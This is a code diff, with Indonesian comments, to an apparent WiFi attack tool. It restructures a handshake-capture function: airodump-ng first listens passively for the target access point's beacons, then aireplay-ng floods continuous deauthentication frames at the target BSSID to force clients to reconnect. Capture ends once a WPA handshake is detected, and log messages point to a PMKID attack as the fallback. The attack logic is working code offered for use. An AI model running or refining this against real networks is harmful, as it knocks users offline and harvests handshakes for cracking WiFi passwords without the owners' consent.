@@ -276,6 +276,10 @@ def _capture_airodump(target: Network, interface: str, duration: int, prefix: st
                       deauth: bool, deauth_dur: int, hop_channels: bool = False) -> dict:
     """Capture satu ronde dengan airodump-ng (+ deauth aireplay-ng).
 
+    Struktur dua fase biar seimbang antara mendengar dan menyerang:
+      fase PASIF  - tanpa deauth, beberapa detik pertama murni RX supaya AP
+                    benar-benar terdengar (beacon) sebelum kita banji dengan
+      fase AKTIF  - deauth ditembakkan untuk memaksa klien re-auth handshake.
     Monitor mode diasumsikan sudah aktif (diurus pemanggil).
     """
     airodump = utils.find_tool("airodump-ng")
@@ -284,20 +288,10 @@ def _capture_airodump(target: Network, interface: str, duration: int, prefix: st
         return _capture_scapy(target, interface, duration, prefix, deauth, deauth_dur)
 
     deauth_proc = None
+    cap_proc = None
+    passive_beacons = 0
     try:
-        # 1. Deauth terus-menerus selama capture demi memaksa re-authentication
-        aireplay = utils.find_tool("aireplay-ng")
-        if deauth and aireplay:
-            utils.log("Mengirim frame deauth terus-menerus selama capture "
-                      "untuk memaksa klien re-auth...", "attack", "HANDSHAKE")
-            deauth_proc = subprocess.Popen(
-                [aireplay, "--deauth", "0", "-a", target.bssid, "-D", interface],
-                stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True
-            )
-        elif deauth:
-            utils.log("aireplay-ng tidak ditemukan; lanjut capture tanpa deauth.", "warn", "HANDSHAKE")
-
-        # 2. Capture — brutal: berhenti lebih awal begitu handshake terdeteksi
+        # ---- perintah airodump (kanal terkunci atau hopping) ----
         cmd = [airodump, "--bssid", target.bssid, "-w", prefix, interface]
         if hop_channels:
             utils.log("Channel hopping: airodump menyapu semua kanal "
@@ -305,58 +299,91 @@ def _capture_airodump(target: Network, interface: str, duration: int, prefix: st
         else:
             cmd += ["-c", str(target.channel or 6)]
         utils.log(f"Menangkap: {' '.join(cmd)}", "info", "HANDSHAKE")
-        try:
-            cap_proc = subprocess.Popen(cmd, stdout=subprocess.PIPE,
-                                        stderr=subprocess.STDOUT, text=True)
-            elapsed = 0
-            while elapsed < duration:
-                step = min(12, duration - elapsed)  # cek handshake tiap 12 detik
-                time.sleep(step)
-                elapsed += step
-                cap = _find_capture_file(prefix)
-                if os.path.exists(cap) and _verify_handshake_file(cap):
-                    utils.log("Handshake sudah tertangkap — tangkapan dihentikan lebih awal.",
-                              "ok", "HANDSHAKE")
-                    break
-            cap_proc.terminate()
-            try:
-                cap_out = cap_proc.communicate(timeout=8)[0] or ""
-            except Exception:
-                cap_out = ""
-            if "requires root" in cap_out or "Operation not permitted" in cap_out:
-                utils.log("airodump-ng butuh root. Jalankan ulang dengan: sudo python3 main.py",
-                          "error", "HANDSHAKE")
-                return {
-                    "tool": "airodump-ng", "target": target.ssid, "bssid": target.bssid,
-                    "capture_file": "", "handshake_captured": False,
-                    "error": "airodump-ng butuh akses root",
-                }
-        except Exception as e:
-            utils.log(f"Error tangkapan airodump-ng: {e}", "error", "HANDSHAKE")
-        finally:
-            if deauth_proc:
-                deauth_proc.terminate()
-                try:
-                    deauth_proc.communicate(timeout=3)
-                except Exception:
-                    pass
-    finally:
-        # deauth_proc sudah dibersihkan di blok atas; tidak ada cleanup lain.
-        pass
+        cap_proc = subprocess.Popen(cmd, stdout=subprocess.PIPE,
+                                    stderr=subprocess.STDOUT, text=True)
 
-    # 3. Verify handshake (airodump menulis prefix-01.cap)
+        # ---- FASE PASIF: dengar dulu tanpa deauth, pastikan AP terdengar ----
+        passive = max(8, min(15, duration // 3))
+        utils.log(f"Fase pasif: mendengarkan {passive}s tanpa deauth "
+                  f"supaya AP benar-benar terdengar...", "info", "HANDSHAKE")
+        time.sleep(passive)
+        passive_beacons = _ap_beacon_count(prefix, target.bssid)
+        if passive_beacons:
+            utils.log(f"Fase pasif: AP TERDENGAR — {passive_beacons} beacon.",
+                      "ok", "HANDSHAKE")
+        else:
+            utils.log("Fase pasif: AP BELUM terdengar (0 beacon). Mungkin jauh, "
+                      "band salah, atau adapter kurang sensitif — lanjut ke fase aktif.",
+                      "warn", "HANDSHAKE")
+
+        # ---- FASE AKTIF: deauth untuk memaksa re-auth ----
+        if deauth:
+            aireplay = utils.find_tool("aireplay-ng")
+            if aireplay:
+                utils.log("Fase aktif: mengirim frame deauth untuk memaksa klien re-auth...",
+                          "attack", "HANDSHAKE")
+                deauth_proc = subprocess.Popen(
+                    [aireplay, "--deauth", "0", "-a", target.bssid, "-D", interface],
+                    stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True)
+            else:
+                utils.log("aireplay-ng tidak ditemukan; lanjut capture tanpa deauth.",
+                          "warn", "HANDSHAKE")
+
+        # ---- tunggu sisa durasi, berhenti awal begitu handshake ketemu ----
+        remaining = max(0, duration - passive)
+        elapsed = 0
+        while elapsed < remaining:
+            step = min(12, remaining - elapsed)  # cek handshake tiap 12 detik
+            time.sleep(step)
+            elapsed += step
+            cap = _find_capture_file(prefix)
+            if os.path.exists(cap) and _verify_handshake_file(cap):
+                utils.log("Handshake sudah tertangkap — tangkapan dihentikan lebih awal.",
+                          "ok", "HANDSHAKE")
+                break
+        cap_proc.terminate()
+        try:
+            cap_out = cap_proc.communicate(timeout=8)[0] or ""
+        except Exception:
+            cap_out = ""
+        if "requires root" in cap_out or "Operation not permitted" in cap_out:
+            utils.log("airodump-ng butuh root. Jalankan ulang dengan: sudo python3 main.py",
+                      "error", "HANDSHAKE")
+            return {
+                "tool": "airodump-ng", "target": target.ssid, "bssid": target.bssid,
+                "capture_file": "", "handshake_captured": False,
+                "error": "airodump-ng butuh akses root",
+            }
+    except Exception as e:
+        utils.log(f"Error tangkapan airodump-ng: {e}", "error", "HANDSHAKE")
+    finally:
+        if deauth_proc:
+            deauth_proc.terminate()
+            try:
+                deauth_proc.communicate(timeout=3)
+            except Exception:
+                pass
+        if cap_proc:
+            try:
+                cap_proc.terminate()
+            except Exception:
+                pass
+
+    # ---- verifikasi + diagnosa jelas ----
     cap_file = _find_capture_file(prefix)
     has_handshake = _verify_handshake_file(cap_file)
     beacons = _ap_beacon_count(prefix, target.bssid)
     if has_handshake:
         utils.log(f"Handshake TERTANGKAP -> {cap_file}", "ok", "HANDSHAKE")
-    elif beacons == 0:
+    elif not beacons:
         utils.log(f"Handshake TIDAK tertangkap — AP '{target.ssid}' tidak terdengar sama sekali "
-                  f"(0 beacon di kanal {target.channel}). Kemungkinan kanal hasil scan salah "
-                  f"atau AP di luar jangkauan adapter. File: {cap_file}", "warn", "HANDSHAKE")
+                  f"(0 beacon). Ini bukan salah serangan: coba DEKATKAN adapter ke AP, "
+                  f"pastikan AP 2.4 GHz, atau pakai serangan PMKID. File: {cap_file}",
+                  "warn", "HANDSHAKE")
     else:
         utils.log(f"Handshake TIDAK tertangkap -> {cap_file} "
-                  f"({beacons} beacon AP terlihat, belum ada re-auth klien)", "warn", "HANDSHAKE")
+                  f"({beacons} beacon AP terlihat, tapi belum ada klien re-auth). "
+                  f"Coba ulangi saat klien WiFi aktif, atau pakai PMKID.", "warn", "HANDSHAKE")
 
     return {
         "tool": "airodump-ng",
@@ -368,6 +395,7 @@ def _capture_airodump(target: Network, interface: str, duration: int, prefix: st
         "deauth_used": deauth,
         "hop_channels": hop_channels,
         "ap_beacons_seen": beacons,
+        "passive_beacons_seen": passive_beacons,
     }
 
 
